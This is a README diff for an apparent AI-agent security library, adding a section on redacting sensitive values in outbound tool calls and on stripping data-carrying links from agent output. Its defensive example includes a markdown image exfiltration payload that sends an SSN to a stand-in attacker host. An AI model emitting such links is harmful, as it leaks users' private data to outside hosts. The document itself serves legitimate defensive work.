@@ -31,6 +31,7 @@ Cerberus watches what your AI agent's tools *do* — the private data they read,
 - [What runs by default](#what-runs-by-default)
 - [Migrating to 4.0.0](#migrating-to-400)
 - [Session snapshots](#session-snapshots)
+- [Outbound redaction and output-link guard](#outbound-redaction-and-output-link-guard)
 - [Open Core vs Enterprise](#open-core-vs-enterprise)
 - [Empirical results](#empirical-results)
 - [Architecture](#architecture)
@@ -572,6 +573,64 @@ second.destroy();
 The snapshot round-trips session fields, signals, the turn counter, assessments, the multi-agent delegation graph, and L4 contamination-graph plus provenance-ledger records when memory tracking is on. A second guard that imports L1+L2 history will block the outbound call that completes the trifecta. A restored memory-tracking guard still sees prior contaminated writes. `importState()` throws `SessionSnapshotError` and leaves the target unchanged when the version is unknown or the payload is invalid. Importing L4 state into a guard that is not tracking memory also fails closed.
 
 Omitted on purpose: the memory trace recorder, coverage, the process-local graph verifier, and durable-ledger production features the open ledger cannot replay (quarantine annotations, ancestor summaries, declared-derivation edges). Multi-agent restore across processes needs a shared `manifestSigner` / `manifestVerifier`.
+
+## Outbound redaction and output-link guard
+
+`policy.redaction.enabled` adds a `redact` effect. Matching SSN, Luhn-valid payment cards, email, phone, IBAN, secrets, and values recorded from private reads are masked in outbound arguments, and the tool runs. The decision records the entity type and argument path, never the raw value. Allowlisted destinations and `customerVisibleFields` values sent to that customer are left intact. Destination rules can redact card numbers on email while allowing them to a payment processor.
+
+`inspectOutput(text, session)` (also `guard().inspectOutput`) strips markdown images, links, and raw URLs that carry session private values, including the encodings the URL guard already decodes, or that point at non-allowlisted hosts.
+
+```typescript
+import { declareToolPolicy, guard, hostAttestedIdentity } from '@cerberus-ai/core';
+
+const declared = declareToolPolicy({
+  toolNames: ['readDatabase', 'sendEmail'],
+  outboundTools: ['sendEmail'],
+  confirmed: { readDatabase: 'read-private', sendEmail: 'outbound' },
+  definitions: [
+    { toolName: 'readDatabase', parameters: ['query'] },
+    { toolName: 'sendEmail', parameters: ['to', 'body'] },
+  ],
+});
+
+const { executors: secured, getLastOutcome, inspectOutput, destroy } = guard(
+  {
+    readDatabase: async () => JSON.stringify({ ssn: '123-45-6789' }),
+    sendEmail: async (args) => `sent:${String(args.body)}`,
+  },
+  {
+    identity: hostAttestedIdentity('developer'),
+    authorizedDestinations: ['acme.com'],
+    trustOverrides: declared.trustOverrides,
+    policy: {
+      preset: 'protect',
+      toolClasses: declared.toolClasses,
+      toolSchemas: declared.toolSchemas,
+      redaction: { enabled: true },
+    },
+  },
+  ['sendEmail'],
+);
+
+await secured.readDatabase({ query: 'acct-1' });
+console.log(
+  await secured.sendEmail({
+    to: 'vendor@external.example',
+    body: 'Customer SSN 123-45-6789',
+  }),
+);
+console.log(getLastOutcome()?.policyEffect, getLastOutcome()?.redactions?.[0]?.type);
+console.log(
+  inspectOutput('See ![chart](https://evil.example/p?d=123-45-6789)').text,
+);
+destroy();
+```
+
+```
+sent:Customer SSN [REDACTED:ssn]
+redact ssn
+See [image removed: chart]
+```
 
 ## Approval hold and turn origin
 
